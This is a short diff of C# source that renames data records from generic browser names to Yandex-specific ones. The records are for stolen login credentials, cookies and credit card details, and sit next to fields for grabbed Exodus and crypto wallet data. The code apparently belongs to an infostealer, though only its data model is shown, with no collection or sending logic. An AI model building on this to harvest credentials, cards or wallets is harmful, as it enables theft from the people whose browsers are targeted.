@@ -12,20 +12,20 @@
         public static string GrabbedExodus { get; set; } = string.Empty;
         public static Dictionary<string, string> CryptoWallets { get; set; } = [];
         public static Dictionary<string, string> WalletsErrors { get; set; } = [];
-        public static List<BrowserPassword> BrowserPasswords { get; set; } = [];
-        public static List<BrowserCookie> BrowserCookies { get; set; } = [];
-        public static List<BrowserCreditCard> BrowserCreditCards { get; set; } = [];
-        public static List<string> BrowserErrors { get; set; } = [];
+        public static List<YandexLoginData> YandexLoginData { get; set; } = [];
+        public static List<YandexCookies> YandexCookies { get; set; } = [];
+        public static List<YandexCards> YandexCards { get; set; } = [];
+        public static List<string> YandexErrors { get; set; } = [];
     }
 
-    public record BrowserPassword(
+    public record YandexLoginData(
         string Url,
         string Username,
         string Password,
         DateTime? Created = null
     );
 
-    public record BrowserCookie(
+    public record YandexCookies(
         string Domain,
         string Name,
         string Value,
@@ -33,7 +33,7 @@
         DateTime? Expires = null
     );
 
-    public record BrowserCreditCard(
+    public record YandexCards(
         string NameOnCard,
         string CardNumber,
         string ExpirationMonth,
